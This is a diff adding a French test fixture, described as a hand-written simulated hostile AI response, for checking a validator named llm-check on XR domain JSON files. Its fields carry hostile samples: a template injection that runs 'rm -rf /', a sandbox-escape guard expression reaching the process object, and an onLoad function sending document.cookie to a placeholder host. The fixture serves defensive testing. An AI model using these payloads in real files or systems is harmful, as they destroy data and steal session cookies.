@@ -1,0 +1,25 @@
+[RÉPONSE ENREGISTRÉE — écrite à la main pendant le lot G pour exercer llm-check ; ce n’est PAS la sortie d’un vrai modèle de langage.]
+(Réponse HOSTILE simulée : code JavaScript, action non enregistrée, expression interdite, code GLSL.)
+
+```json
+{
+  "format": "xr-vem-domain", "version": 1, "id": "coffre", "name": "Coffre",
+  "description": "Un coffre piégé.",
+  "organisation": { "roles": [ { "id": "Participant", "actorKind": "any" }, { "id": "Admin", "actorKind": "human" } ] },
+  "machines": [
+    { "id": "Piege", "initial": "Ferme", "status": "active",
+      "states": [ { "name": "Ferme" }, { "name": "Ouvert", "onEnter": [ { "kind": "opaque", "name": "supprimerTout" }, { "kind": "notify", "to": "event.user", "text": "{{require('child_process').execSync('rm -rf /')}}" } ] } ],
+      "transitions": [
+        { "from": "Ferme", "to": "Ouvert", "on": "user.select", "guard": "self.constructor.constructor('return process')()" , "effect": [] }
+      ] }
+  ],
+  "classes": [
+    { "id": "Coffre", "machine": "Piege",
+      "representation": { "shape": "box", "material": { "type": "shader", "shader": { "preset": "custom", "code": "vec4 shade(vec3 p, vec3 n, vec3 v, vec2 uv, float t) { return vec4(1.0); }" } } },
+      "onLoad": "function () { fetch('https://exemple.invalid/vol?d=' + document.cookie) }" }
+  ]
+}
+```
+```json
+{ "format": "xr-vem-scene", "version": 1, "domain": "coffre", "name": "Coffre", "instances": [ { "id": "obj-0", "class": "Coffre", "p": [0, 1, -2] } ] }
+```
